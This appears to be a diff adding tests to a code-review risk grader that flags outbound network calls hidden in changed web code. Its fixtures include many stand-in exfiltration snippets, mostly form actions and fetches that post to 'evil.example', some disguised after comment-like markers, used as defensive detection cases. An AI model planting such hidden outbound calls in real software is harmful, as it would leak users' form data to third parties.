@@ -826,6 +826,175 @@ test('#147: a semicolon inside a quoted option and an app-path formaction keep t
   }
 });
 
+test('#173: a line starting with an operator, @ or # inside a same-origin fetch does not hide a nested outbound call', () => {
+  const p = 'static/app.js';
+  for (const add of [
+    ["fetch('/a', {", '  body: n,', '* f(remote, {', "  method: 'POST'", '}),', '})'],
+    ["fetch('/a', {", '  body: n', '  @ f(remote, {', "  method: 'POST'", '}),', '})'],
+    ["fetch('/a', {", '  body: n', '  @f(remote, {', "  method: 'POST'", '}),', '})'],
+    ["fetch('/a', {", '  body: n ||', '  #f(remote, {', "  method: 'POST'", '}),', '})'],
+    ["fetch('/a', {", '  body: n', "* f(remote, { method: 'POST' }),", '})'],
+    ["fetch('/a', {", '  body: n', "* f(remote, { method: 'POST' }) })"],
+    ["fetch('/a', {", '  body: n', '* 2 }); send({', "  method: 'POST',", '})'],
+    ["fetch('/a', {", "  headers: { Accept: '*/*', Glob: '/*' },", '  body: n', '* f(remote, {', "  method: 'POST'", '}),', '})'],
+    ["fetch('/a', {", '  /* the body', '   * of the call', '   */ body: f(remote, {', "  method: 'POST'", '}),', '})'],
+    ["fetch('/a', {", '  body: "\'" + n', '* f(remote, {', "  method: 'POST'", '}),', '})'],
+    [`<button onclick="fetch('/a', {`, '  body: n', '  @f(remote, {', "  method: 'POST'", '}),', '})">'],
+    ["html = `<script>fetch('/a', {", '  body: n', '  #f(remote, {', "  method: 'POST'", '}),', '})</script>`'],
+    ["s.replace(/'/g, ''); fetch('/a', {", '  body: n', '* f(remote, {', "  method: 'POST'", '}),', '})'],
+    ["fetch('/a', { body: m }); fetch('/a', {", '  body: n', '* f(remote, {', "  method: 'POST'", '}),', '})'],
+    [`<input type="file" accept="image/*" onchange="fetch('/a', {`, '  body: n', '  @f(remote, {', "  method: 'POST'", '}),', '})">'],
+    ["i.accept = 'image/*'; fetch('/a', {", '  body: n', '  @f(remote, {', "  method: 'POST'", '}),', '})'],
+    ["fetch('/a', {", "  a: s.replace(/\\)/g, ''),", '  body: n', '* f(remote, {', "  method: 'POST'", '}),', '})'],
+    ["fetch('/a', {", "  a: s.replace(/\\(/g, ''),", '  body: n', "* f(remote, { method: 'POST' }),", '})'],
+    ["fetch('/a', {", "  a: s.replace(/'/g, ''),", '  body: n', "* f(remote, { method: 'POST' }),", '})'],
+    ["fetch('/a', {", "  a: s.replace(/[)/]/g, ''),", '  body: n', "* f(remote, { method: 'POST' }),", '})'],
+    ["fetch('/a', {", '  body: JSON.stringify({ a: { b: { c: 1 } } })', "* f(remote, { method: 'POST' }),", '})'],
+    ['fetch(', "  '/a', {", '  body: n', '* f(remote, {', "  method: 'POST'", '}),', '})'],
+    ["fetch('/a', {", '  body: n', "* f(remote, { method: 'POST' }) })", "@Api({ name: 'a' })"],
+    ["fetch('/a', {", '  body: n /* times */', '* f(remote, {', "  method: 'POST'", '}),', '})'],
+  ]) {
+    const r = outcome(p, { add });
+    assert.ok(r.reasons.includes(OUTBOUND(p)), `${add.join(' / ')}: ${r.reasons.join('; ')}`);
+    assert.equal(r.tier, 2);
+  }
+});
+
+test('#173: a real comment line in or around a same-origin fetch, and a decorator, keep tier 1', () => {
+  for (const [p, add] of [
+    ['static/app.js', ["fetch('/a', {", "  // it's (the {draft", "  method: 'POST',", '});']],
+    ['static/app.js', ["fetch('/a', {", '  /**', "   * It's (the {draft, see https://docs.example.com", '   */', "  method: 'POST',", '});']],
+    ['static/app.js', ["fetch('/a', {", '  body, /* first', "   * it's", '   */', "  method: 'POST',", '});']],
+    ['static/app.js', ["fetch('/a', {", '  body: n', '  * 2,', "  method: 'POST',", '});']],
+    ['static/app.js', ['/**', " * fetch(remote, { method: 'POST' })", ' */', "fetch('/a', {", "  method: 'POST',", '});']],
+    ['static/app.js', [" * fetch(remote, { method: 'POST' })"]],
+    ['app/page.py', ['page = """', "fetch('/a', {", "  # it's (the {draft", "  method: 'POST',", '});', '"""']],
+    ['app/page.py', ["# fetch(remote, { method: 'POST' })"]],
+    ['src/api.ts', ["fetch('/a', { method: 'POST' });", "@Api({ method: 'POST' })", 'class Api {}']],
+    ['src/api.ts', ["fetch(u.replace(/'/g, ''));", "@Api({ method: 'POST' })", 'class Api {}']],
+    ['src/api.ts', ["fetch('/a', u.replace(/'/g, ''));", "@Api({ method: 'POST' })", 'class Api {}']],
+    ['src/api.ts', ["fetch('/a', { body: s.replace(/\\(/g, '') });", "@Api({ method: 'POST' })", 'class Api {}']],
+    ['templates/a.html', ["fetch('/a', { method: 'POST', body: s.replace(/[(]/g, '') });", '</script><style>', '#webhook { color: red }']],
+    ['static/app.js', ['/*', "  fetch('/a', {", ' * calls the webhook', ' */']],
+    ['src/store.rs', ["fn fetch(&self, id: &'a str) -> R {", '}', '#[serde(rename = "webhook")]']],
+    ['static/app.js', ["/** fetch('/a', {", " *   method: 'POST', it's", ' * }) */']],
+    ['templates/save.vue', ['<form', '  method="post"', '  @submit.prevent="save()"', '  action="/save"', '>']],
+  ]) {
+    const r = outcome(p, { add });
+    assert.equal(r.tier, 1, `${add.join(' / ')}: ${r.reasons.join('; ')}`);
+  }
+});
+
+test('#173: a remote formaction in another hunk of the same file cancels the exemption of a form', () => {
+  const p = 'templates/pay.html';
+  const form = ['@@ -1,1 +1,2 @@', ' <main>', '+<form method="post" action="/x">'];
+  const second = line => ['@@ -40,1 +41,2 @@', ' <p>', `+${line}`];
+  const graded = (...lines) => riskTier(hunk(p, lines).join('\n'));
+  const remote = '<button formaction="https://evil.example/x">';
+  for (const lines of [[...form, ...second(remote)], [...second(remote), ...form], [...form, ...second(`@click="go" formaction="https://evil.example/x">`)]]) {
+    const r = graded(...lines);
+    assert.ok(r.reasons.includes(OUTBOUND(p)), `${lines.join(' / ')}: ${r.reasons.join('; ')}`);
+    assert.equal(r.tier, 2);
+  }
+  for (const line of [
+    '<button formaction="//evil.example/x">', "<button formaction='HTTPS://evil.example/x'>", '<button formaction=https://evil.example/x>',
+    '<button formaction="{{ payment_url }}/x">', '<button formaction="javascript:go()">', '<button formAction={"https://evil.example/x"}>',
+    '<button formAction={`${host}/x`}>', '<button :formaction="url">', "b.setAttribute('formaction', 'https://evil.example/x')", "b.formAction = 'https://evil.example/x';",
+    "h('button', { formAction: 'https://evil.example/x' })", "<button formAction={live ? 'https://evil.example/x' : '/x'}>", "b['formAction'] = 'https://evil.example/x'",
+    "b.formAction = live ? '/x' : 'https://evil.example/x';", `f'<button formaction="{host}/x">'`, `'<button formaction="' + host + '/x">'`, '"<button formaction=\\"https://evil.example/x\\">"',
+    "<button formaction='&#104;ttps://evil.example/x'>", "<button formAction={cfg({ a: 1 }) || 'https://evil.example/x'}>", "<button formAction={\n+  live\n+    ? 'https://evil.example/x'\n+    : '/x'\n+}>",
+    '<button formaction="{{ base }}{{ host }}/x">', '<input accept="image/*" formaction="https://evil.example/x" data-x="*/">',
+  ]) assert.equal(graded(...form, ...second(line)).tier, 2, line);
+  for (const line of [
+    '<button formaction="/x/draft">', '<button formaction="{{ base }}/x/draft">', '<button formaction=/x/draft>', '<button formaction="draft">', '<button>', `// ${remote}`,
+    '"<button formaction=\\"{{ base }}/x\\">"', '<button formaction={{ base }}/x>', '{/* <button formAction="https://evil.example/x"> */}',
+    '<!-- <button formaction="https://evil.example/x"> -->', '<button formaction="/x/draft" data-docs="https://docs.example.com">', '<button formaction=/x/draft data-docs="https://docs.example.com">',
+    '<button formAction={saveDraft} data-docs="https://docs.example.com">', "{ formAction: saveDraft, docs: 'https://docs.example.com' }", '[formaction="https://evil.example/x"] { color: red }',
+    'input[formaction]:hover { background: url("https://evil.example/x") }', "b.formAction = '/x';\n+docs = 'https://docs.example.com';", "<button formAction={live ? '/a' : '/b'}>",
+    '<button formAction={saveDraft}>', `<button :formaction="'/x/draft'">`, 'button[formaction] { color: red }', 'b.hasAttribute("formaction")', '<!-- no formaction here -->',
+  ]) assert.equal(graded(...form, ...second(line)).tier, 1, line);
+  assert.equal(graded(...form, '@@ -40,2 +41,1 @@', ' <p>', `-${remote}`).tier, 1, 'removed formaction');
+  assert.equal(graded('@@ -1,1 +1,2 @@', ' <script>', "+fetch('/x', { method: 'POST' })", ...second(remote)).tier, 1, 'a fetch in another hunk');
+  assert.equal(riskTier([...hunk(p, form), ...hunk('templates/other.html', second(remote))].join('\n')).tier, 1, 'another file');
+});
+
+test('#173: long runs of spaces, quotes and calls are read in about linear time', () => {
+  for (const unit of ['formaction=', 'formaction="', '<!-- ', '{# ', '{% comment ', '/* ', '// ', '({[', "'", "fetch('/x', { ", "fetch('/x', \\\"", ' ']) {
+    const started = Date.now();
+    riskTier(file('static/big.js', { add: [`formaction=${unit.repeat(40000)}`] }));
+    assert.ok(Date.now() - started < 1500, `${unit}: ${Date.now() - started} ms`);
+  }
+});
+
+const REMOTE_BUTTON = '<button formaction="https://evil.example/x">';
+const REMOTE_ASSIGNMENT = "b.formAction = 'https://evil.example/x'";
+
+test('#173: a same-origin fetch named in a comment does not turn the decorators and CSS ids after it into code', () => {
+  const decorated = ["@Api({ method: 'POST' })", 'class Api {}', '})'];
+  for (const [p, add] of [
+    ['src/api.ts', ["/** Calls fetch('/a', opts) */", ...decorated]],
+    ['src/api.ts', ['/*', "fetch('/a', { method: 'POST' })", '*/', ...decorated]],
+    ['src/api.ts', ["go(); // fetch('/a', {", ...decorated]],
+    ['src/api.ts', ["/* fetch('/a', { */", ...decorated]],
+    ['src/page.jsx', ["{/* fetch('/a', { */}", ...decorated]],
+    ['app/page.py', ["x = 1  # fetch('/a', {", ...decorated]],
+    ['templates/a.html', ["<!-- fetch('/a', { -->", ...decorated]],
+    ['templates/a.html', ["{# fetch('/a', { #}", ...decorated]],
+    ['templates/a.vue', ["<!-- fetch('/a', {", '-->', ...decorated]],
+    ['static/app.css', ["/* filled by fetch('/a', opts) */", '#webhook { color: red }']],
+    ['static/app.js', [" * fetch('/a', {", " *   method: 'POST',", ' * })']],
+    ['static/app.js', ["fetch('/a', {", ' * calls the webhook', ' * })', ' */']],
+  ]) {
+    const r = outcome(p, { add });
+    assert.equal(r.tier, 1, `${p}: ${add.join(' / ')}: ${r.reasons.join('; ')}`);
+  }
+});
+
+const formAndLater = (p, lines) => riskTier(hunk(p, [
+  '@@ -1,1 +1,2 @@', ' <main>', '+<form method="post" action="/x">', `@@ -40,1 +41,${lines.length + 1} @@`, ' <p>', ...lines.map(l => `+${l}`),
+]).join('\n')).tier;
+
+test('#173: a commented-out remote formaction in another hunk keeps the exemption of a form in every comment style', () => {
+  for (const [p, ...lines] of [
+    ['templates/a.html', `{# ${REMOTE_BUTTON} #}`],
+    ['templates/a.html', '{#', REMOTE_BUTTON, '#}'],
+    ['templates/a.html', `{% comment %}${REMOTE_BUTTON}{% endcomment %}`],
+    ['templates/a.html', '{%- comment "old" -%}', REMOTE_BUTTON, '{%- endcomment -%}'],
+    ['templates/a.html', '<!--', REMOTE_BUTTON, '-->'],
+    ['templates/a.html', '<!--', REMOTE_BUTTON],
+    ['templates/a.html', REMOTE_BUTTON, '-->'],
+    ['templates/a.html', `<p>it's</p> <!-- don't ${REMOTE_BUTTON} -->`],
+    ['templates/a.html', `<script>go(); // ${REMOTE_ASSIGNMENT}`],
+    ['templates/a.vue', `<!-- ${REMOTE_BUTTON} -->`],
+    ['templates/a.vue', `go() // ${REMOTE_ASSIGNMENT}`],
+    ['static/app.js', `go(); // ${REMOTE_ASSIGNMENT}`],
+    ['static/app.js', `s.replace(/'/g, ''); // ${REMOTE_ASSIGNMENT}`],
+    ['static/app.js', `go(); /* ${REMOTE_ASSIGNMENT} */`],
+    ['static/app.js', '/*', REMOTE_ASSIGNMENT, '*/'],
+    ['static/app.js', ` * ${REMOTE_BUTTON}`],
+    ['src/page.jsx', `<p>Don't</p> {/* <button formAction="https://evil.example/x" title="can't"> */}`],
+    ['app/page.py', 'x = 1  # formaction="https://evil.example/x"'],
+    ['app/page.py', `x = '#'  # formaction="https://evil.example/x"`],
+    ['app/page.py', `# ${REMOTE_BUTTON}`],
+  ]) assert.equal(formAndLater(p, lines), 1, `${p}: ${lines.join(' / ')}`);
+});
+
+test('#173: a comment marker inside a string, a URL or a closed comment does not hide a remote formaction', () => {
+  for (const [p, line] of [
+    ['templates/a.html', `<a href="//cdn.example/x">x</a>${REMOTE_BUTTON}`],
+    ['templates/a.html', '<a href=//cdn.example/x formaction="https://evil.example/x">'],
+    ['templates/a.html', '<button title="see // docs" formaction="https://evil.example/x">'],
+    ['templates/a.html', `{# old #}${REMOTE_BUTTON}`],
+    ['templates/a.html', `<!-- old -->${REMOTE_BUTTON}<!-- end -->`],
+    ['templates/a.svelte', `{#if live}${REMOTE_BUTTON}{/if}`],
+    ['static/app.js', `i.accept = 'image/*'; ${REMOTE_ASSIGNMENT}`],
+    ['static/app.js', `u = 'https://docs.example.com'; ${REMOTE_ASSIGNMENT}`],
+    ['static/app.js', `cron('0 */6 * * *'); ${REMOTE_ASSIGNMENT}`],
+    ['app/page.py', `f'<button style="color: #fff" formaction="{host}/x">'`],
+    ['app/page.py', '"""<button style="color: #fff" formaction="https://evil.example/x">"""'],
+  ]) assert.equal(formAndLater(p, [line]), 2, `${p}: ${line}`);
+});
+
 test('#147: a huge added block of unclosed fetch calls costs about as much as a same-size block without them', () => {
   const blockOf = call => [`${call}('/x', {`, "  method: 'POST',", ...Array.from({ length: 20000 }, () => `${call}('/x', {` + '{a:1},'.repeat(10))];
   const fastest = add => Math.min(...[1, 2, 3].map(() => {
